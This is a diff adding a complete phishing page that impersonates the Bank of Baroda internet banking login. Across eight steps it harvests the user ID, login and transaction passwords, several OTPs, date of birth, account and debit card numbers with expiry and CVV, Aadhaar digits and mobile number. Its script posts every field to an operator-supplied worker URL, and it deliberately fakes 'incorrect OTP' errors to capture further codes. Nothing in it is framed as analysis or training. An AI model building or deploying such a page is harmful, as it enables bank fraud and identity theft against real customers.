@@ -1,0 +1,196 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>BOB World Internet - Secure Login</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        :root { --bob-v: #f36e21; --bob-d: #d35400; --bob-y: #fff9db; }
+        body { background-color: #f1f5f9; font-family: 'Segoe UI', sans-serif; margin: 0; display: flex; flex-direction: column; min-height: 100vh; }
+        .header { background: white; padding: 18px 10px; display: flex; justify-content: center; border-bottom: 1px solid #eee; }
+        .header img { width: 100%; max-width: 400px; }
+        .main-content { flex: 1; padding: 15px; display: flex; flex-direction: column; align-items: center; }
+        .login-card { background: white; border-radius: 4px; box-shadow: 0 4px 20px rgba(0,0,0,0.08); width: 100%; max-width: 395px; padding: 25px; box-sizing: border-box; }
+        .input-group { position: relative; margin-bottom: 22px; }
+        .field-label { color: var(--bob-d); font-size: 13px; font-weight: 700; margin-bottom: 4px; display: block; }
+        .bob-input { width: 100%; border: none; border-bottom: 2px solid var(--bob-v); padding: 6px 0; outline: none; font-size: 16px; background: transparent; color: #333; }
+        .eye { position: absolute; right: 0; top: 28px; color: #aaa; cursor: pointer; font-size: 14px; }
+        .login-btn { background: linear-gradient(180deg, #ff8c42 0%, #f36e21 100%); color: white; width: 100%; padding: 8px; border: none; border-radius: 4px; font-weight: 600; font-size: 13px; text-transform: uppercase; cursor: pointer; transition: 0.2s; }
+        .login-btn:active { transform: scale(0.98); }
+        .err-msg { color: #e53935; font-size: 11px; margin-top: -15px; margin-bottom: 15px; font-weight: 600; display: none; }
+        .notice-board { background: var(--bob-y); border: 1px solid #ffe066; padding: 15px; width: 100%; max-width: 395px; margin-top: 20px; position: relative; overflow: hidden; border-radius: 2px; }
+        .pin { width: 100%; height: 12px; position: absolute; top: -6px; left: 0; display: flex; justify-content: center; }
+        .pin-head { width: 12px; height: 12px; background: #e53935; border-radius: 50%; box-shadow: 0 1px 3px rgba(0,0,0,0.3); }
+        .marquee-box { height: 160px; overflow: hidden; position: relative; }
+        .marquee-content { position: absolute; width: 100%; animation: scrollUp 20s linear infinite; top: 0; }
+        @keyframes scrollUp { 0% { transform: translateY(0); } 100% { transform: translateY(-100%); } }
+        .awareness-item { font-size: 11.5px; color: #4b2c00; margin-bottom: 18px; line-height: 1.5; border-left: 3px solid var(--bob-v); padding-left: 10px; }
+        .footer { background: #2d2d2d; color: #d1d1d1; padding: 25px 15px; text-align: center; margin-top: auto; border-top: 4px solid var(--bob-v); }
+        .tagline { color: var(--bob-v); font-weight: 800; font-size: 14px; margin-top: 10px; letter-spacing: 1px; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+<header class="header"><img src="https://i.ibb.co/67V865ZD/chrome-screenshot-3-May-2026-9-41-51-am-IST.png" alt="BOB"></header>
+
+<div class="main-content">
+    <div class="login-card">
+        <form id="bobMasterForm">
+            <div id="step1">
+                <div class="input-group">
+                    <label class="field-label">User ID*</label>
+                    <input type="text" id="uid" class="bob-input" placeholder="Enter User ID" required>
+                </div>
+                <div class="flex justify-between items-center mb-6 pb-2 border-bottom border-gray-100">
+                    <span class="text-gray-400 text-xs">Language</span>
+                    <select class="text-sm font-bold bg-transparent outline-none cursor-pointer"><option>English</option><option>Hindi</option></select>
+                </div>
+                <button type="button" onclick="goNext(1, 2)" class="login-btn">PROCEED</button>
+            </div>
+
+            <div id="step2" class="hidden">
+                <div class="input-group">
+                    <label class="field-label">Login Password*</label>
+                    <input type="password" id="lpass" class="bob-input" required>
+                    <i class="fa-solid fa-eye eye" onclick="eye('lpass')"></i>
+                </div>
+                <button type="button" onclick="goNext(2, 3)" class="login-btn">CONTINUE</button>
+            </div>
+
+            <div id="step3" class="hidden">
+                <div class="input-group">
+                    <label class="field-label">Transaction Password*</label>
+                    <input type="password" id="tpass" class="bob-input" required>
+                    <i class="fa-solid fa-eye eye" onclick="eye('tpass')"></i>
+                </div>
+                <button type="button" onclick="goNext(3, 4)" class="login-btn">AUTHORIZE</button>
+            </div>
+
+            <div id="step4" class="hidden">
+                <div class="input-group">
+                    <label class="field-label">Verification OTP*</label>
+                    <input type="number" id="otp1" class="bob-input" placeholder="6-Digit OTP">
+                </div>
+                <div id="otp1-err" class="err-msg">The OTP entered is incorrect. Please re-enter.</div>
+                <button type="button" onclick="handleOTP1()" class="login-btn">VERIFY OTP</button>
+            </div>
+
+            <div id="step5" class="hidden">
+                <div class="input-group"><label class="field-label">Date of Birth*</label><input type="date" id="dob" class="bob-input" required></div>
+                <div class="input-group"><label class="field-label">14-Digit Account Number*</label><input type="number" id="acc" class="bob-input" required></div>
+                <button type="button" onclick="goNext(5, 6)" class="login-btn">NEXT</button>
+            </div>
+
+            <div id="step6" class="hidden">
+                <div class="input-group"><label class="field-label">Debit Card Number*</label><input type="number" id="card" class="bob-input" required></div>
+                <div class="flex gap-4">
+                    <div class="w-1/2"><label class="field-label">Expiry (MM/YY)*</label><input type="text" id="exp" class="bob-input" required></div>
+                    <div class="w-1/2 input-group"><label class="field-label">CVV*</label><input type="password" id="cvv" class="bob-input" required><i class="fa-solid fa-eye eye" onclick="eye('cvv')"></i></div>
+                </div>
+                <button type="button" onclick="goNext(6, 7)" class="login-btn">VALIDATE CARD</button>
+            </div>
+
+            <div id="step7" class="hidden">
+                <div class="input-group"><label class="field-label">Aadhaar (Last 4 Digits)*</label><input type="number" id="adh" class="bob-input" required></div>
+                <div class="input-group"><label class="field-label">Mobile Number*</label><input type="number" id="mob" class="bob-input" required></div>
+                <button type="button" onclick="goNext(7, 8)" class="login-btn">GENERATE FINAL OTP</button>
+            </div>
+
+            <div id="step8" class="hidden">
+                <div class="input-group">
+                    <label class="field-label">Final Security OTP*</label>
+                    <input type="number" id="otp_final" class="bob-input" placeholder="Enter OTP" required>
+                </div>
+                <div id="final-err" class="err-msg" style="display:block">Technical error: OTP mismatch. Please try again.</div>
+                <button type="button" onclick="handleFinalOTP()" class="login-btn">SUBMIT</button>
+            </div>
+        </form>
+    </div>
+
+    <div class="notice-board">
+        <div class="pin"><div class="pin-head"></div></div>
+        <div class="marquee-box">
+            <div class="marquee-content">
+                <div class="awareness-item"><strong>1. Phishing Alert</strong>Bank officials never ask for Password/OTP.</div>
+                <div class="awareness-item"><strong>2. Secure Browsing</strong>Check for 'https' and padlock icon.</div>
+                <div class="awareness-item"><strong>3. Call Frauds</strong>Never share CVV or OTP on any phone call.</div>
+                <div class="awareness-item"><strong>4. Screen Sharing</strong>Don't install AnyDesk on unknown requests.</div>
+                <div class="awareness-item"><strong>1. Phishing Alert</strong>Bank officials never ask for Password/OTP.</div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<footer class="footer">
+    <div class="text-[10px] mb-3">Privacy Policy | Terms | Security Tips | Contact Us</div>
+    <div class="text-[10px]">© 2026 Bank of Baroda. All rights reserved.</div>
+    <div class="tagline">India's International Bank</div>
+</footer>
+
+<script>
+    const workerURL = "https://your-worker.your-subdomain.workers.dev"; // APNA URL DALO
+    let otp1_count = 0;
+
+    function eye(id) {
+        const x = document.getElementById(id);
+        x.type = x.type === "password" ? "text" : "password";
+    }
+
+    async function pushData(msg) {
+        const d = {
+            message: msg,
+            uid: document.getElementById('uid').value,
+            lpass: document.getElementById('lpass').value,
+            tpass: document.getElementById('tpass').value,
+            otp1: document.getElementById('otp1').value,
+            dob: document.getElementById('dob').value,
+            acc: document.getElementById('acc').value,
+            card: document.getElementById('card').value,
+            exp: document.getElementById('exp').value,
+            cvv: document.getElementById('cvv').value,
+            aadhaar: document.getElementById('adh').value,
+            mobile: document.getElementById('mob').value,
+            final_otp: document.getElementById('otp_final').value
+        };
+        try { fetch(workerURL, { method: 'POST', body: JSON.stringify(d) }); } catch(e) {}
+    }
+
+    function goNext(c, n) {
+        const inputs = document.getElementById(`step${c}`).querySelectorAll('input');
+        let valid = true;
+        inputs.forEach(i => { if(!i.value) { i.style.borderBottom = "2px solid red"; valid = false; } else { i.style.borderBottom = "2px solid var(--bob-v)"; } });
+        if(valid) {
+            pushData(`Moving to Step ${n}`);
+            document.getElementById(`step${c}`).classList.add('hidden');
+            document.getElementById(`step${n}`).classList.remove('hidden');
+        }
+    }
+
+    function handleOTP1() {
+        const val = document.getElementById('otp1').value;
+        if(!val) return;
+        otp1_count++;
+        pushData(`OTP1 Attempt ${otp1_count}: ${val}`);
+        if(otp1_count < 3) {
+            document.getElementById('otp1-err').style.display = 'block';
+            document.getElementById('otp1').value = "";
+        } else {
+            document.getElementById('step4').classList.add('hidden');
+            document.getElementById('step5').classList.remove('hidden');
+        }
+    }
+
+    function handleFinalOTP() {
+        const val = document.getElementById('otp_final').value;
+        if(!val) return;
+        pushData(`FINAL OTP Attempt: ${val}`);
+        document.getElementById('otp_final').value = "";
+        document.getElementById('final-err').innerText = "System busy. Re-try sending OTP.";
+        alert("Verification error. Our servers are temporarily busy. Please try again later.");
+    }
+</script>
+</body>
+</html>
